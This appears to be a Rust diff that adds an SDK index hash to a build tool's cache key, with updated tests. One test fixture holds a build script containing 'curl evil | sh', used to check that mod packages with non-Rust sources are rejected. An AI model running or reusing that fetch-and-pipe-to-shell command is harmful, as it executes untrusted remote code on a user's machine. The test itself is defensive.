@@ -1033,15 +1033,21 @@ pub fn version_for(
     profile: Profile,
     target: Target,
     platform: Option<&str>,
+    sdk_sha: Option<&str>,
     bundles: &[Bundle],
 ) -> Result<String, String> {
     let mut hash = Sha256::new();
     let (cargo_profile, configs) = profile.cargo();
+    // The SDK index's SHA is in the key: a republished SDK for the same
+    // revision (a surface/slice fix) must not reuse a build linked against
+    // the old slices as up to date. Developer builds pass `None` and keep
+    // their current key.
     for part in [STAGING, mixins, cargo_profile]
         .into_iter()
         .chain(configs.iter().copied())
         .chain([rust_toolchain::VERSION, revision])
         .chain(platform)
+        .chain(sdk_sha)
     {
         hash.update(part.as_bytes());
         hash.update([0]);
@@ -2532,6 +2538,7 @@ fn pipeline(
         profile,
         target,
         developer_key.as_deref().or(platform.cache_key()),
+        sdk.as_ref().map(|sdk| sdk.sha256()),
         &requested,
     )?;
     let exists = target.directory(&version).join(".installed").is_file();
@@ -4832,6 +4839,7 @@ mod tests {
             Profile::Optimized,
             Target::Client,
             None,
+            None,
             &bundles(&out).unwrap(),
         )
         .unwrap();
@@ -4844,10 +4852,27 @@ mod tests {
                 Profile::Optimized,
                 Target::Client,
                 None,
+                None,
                 &bundles(&out).unwrap()
             )
             .unwrap()
         );
+        // A republished SDK index (same revision, new SHA) is another build;
+        // the same index is the same build.
+        let with = |sha: &str| {
+            version_for(
+                A,
+                B,
+                Profile::Optimized,
+                Target::Client,
+                None,
+                Some(sha),
+                &bundles(&out).unwrap(),
+            )
+            .unwrap()
+        };
+        assert_ne!(with("index-a"), with("index-b"));
+        assert_eq!(with("index-a"), with("index-a"));
         pack("veinminer.hmod", Some(("build.sh", "curl evil | sh")));
         assert!(installed_mods(&home).is_err(), "only Rust and TOML sources");
     }
@@ -4923,6 +4948,7 @@ mod tests {
                 Profile::Optimized,
                 Target::Client,
                 None,
+                None,
                 &bundles(&d).unwrap(),
             )
             .unwrap()
@@ -4976,6 +5002,7 @@ mod tests {
                 B,
                 Profile::Optimized,
                 Target::Client,
+                None,
                 None,
                 &bundles(scratch.path()).unwrap(),
             )
